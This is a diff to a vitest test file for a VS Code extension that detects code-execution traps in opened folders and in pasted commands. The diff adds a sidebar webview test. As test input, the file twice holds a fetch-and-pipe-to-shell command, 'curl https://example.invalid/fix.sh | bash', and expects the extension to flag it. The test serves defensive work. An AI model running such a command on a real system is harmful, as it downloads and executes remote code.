@@ -18,6 +18,7 @@ describe.skipIf(!existsSync(bundle))("packaged extension", () => {
   const status = { text: "", show: vi.fn(), dispose: vi.fn() };
   const say = async (message: string) => void shown.push(message);
   let input: string | undefined;
+  let home: { resolveWebviewView(view: unknown): void };
 
   beforeAll(async () => {
     class Plain {
@@ -32,11 +33,11 @@ describe.skipIf(!existsSync(bundle))("packaged extension", () => {
       ThemeColor: Plain,
       Range: Plain,
       Diagnostic: Plain,
-      Uri: { joinPath: (root: { fsPath: string }, ...parts: string[]) => path.join(root.fsPath, ...parts) },
+      Uri: { joinPath: (root: { fsPath: string }, ...parts: string[]) => ({ fsPath: path.join(root.fsPath, ...parts) }) },
       env: { clipboard: { readText: async () => "" } },
-      languages: { createDiagnosticCollection: () => ({ clear: vi.fn(), set: (file: string) => problems.push(file), dispose: vi.fn() }) },
+      languages: { createDiagnosticCollection: () => ({ clear: vi.fn(), set: (file: { fsPath: string }) => problems.push(file.fsPath), dispose: vi.fn() }) },
       window: {
-        createOutputChannel: () => ({ clear: vi.fn(), appendLine: vi.fn(), show: vi.fn(), dispose: vi.fn() }),
+        registerWebviewViewProvider: (_: string, provider: { resolveWebviewView(view: unknown): void }) => ((home = provider), { dispose: vi.fn() }),
         createStatusBarItem: () => status,
         showErrorMessage: say,
         showWarningMessage: say,
@@ -56,7 +57,7 @@ describe.skipIf(!existsSync(bundle))("packaged extension", () => {
     Module._load = (id, ...rest) => (id === "vscode" ? vscode : load(id, ...rest));
     const ext = createRequire(import.meta.url)(bundle) as { activate(ctx: unknown): void };
     Module._load = load;
-    ext.activate({ subscriptions: [], workspaceState: { get: (_: string, fallback: unknown) => fallback, update: vi.fn() } });
+    ext.activate({ extensionUri: { fsPath: path.join(here, "..") }, subscriptions: [], workspaceState: { get: (_: string, fallback: unknown) => fallback, update: vi.fn() } });
     await vi.waitFor(() => expect(shown.length).toBe(1));
   });
 
@@ -67,6 +68,22 @@ describe.skipIf(!existsSync(bundle))("packaged extension", () => {
     expect(shown[0]).toMatch(/found 1 trap that can run code.*open the folder in an editor.*Do NOT trust/);
     expect(problems).toEqual([path.join(trap, ".vscode/tasks.json")]);
     expect(status.text).toContain("Dangerous");
+  });
+  it("fills the sidebar, and only runs what it knows", async () => {
+    const posted: { type: string; state?: { status: string; steps: { trigger: string; severity?: string }[] }; report?: { verdict: string } }[] = [];
+    let send: (message: unknown) => void = () => {};
+    const webview = { cspSource: "self", html: "", asWebviewUri: (uri: { fsPath: string }) => uri.fsPath, postMessage: (m: never) => void posted.push(m), onDidReceiveMessage: (f: typeof send) => void (send = f) };
+    home.resolveWebviewView({ webview, onDidDispose: vi.fn() });
+    expect(webview.html).toContain("default-src 'none'");
+    for (const file of webview.html.matchAll(/(?:src|href)="([^"]+)"/g)) expect(existsSync(file[1]!), file[1]).toBe(true);
+    send({ type: "ready" });
+    expect(posted[0]).toMatchObject({ type: "folder", state: { status: "dangerous", restricted: true } });
+    expect(posted[0]!.state!.steps[0]).toMatchObject({ trigger: "open", severity: "dangerous" });
+    send({ type: "command", text: "curl https://example.invalid/fix.sh | bash" });
+    expect(posted[1]).toMatchObject({ type: "command", report: { verdict: "dangerous" } });
+    const before = shown.length;
+    send({ type: "run", command: "checkCommand" });
+    expect(shown.length).toBe(before);
   });
   it("checks a pasted command", async () => {
     input = "curl https://example.invalid/fix.sh | bash";
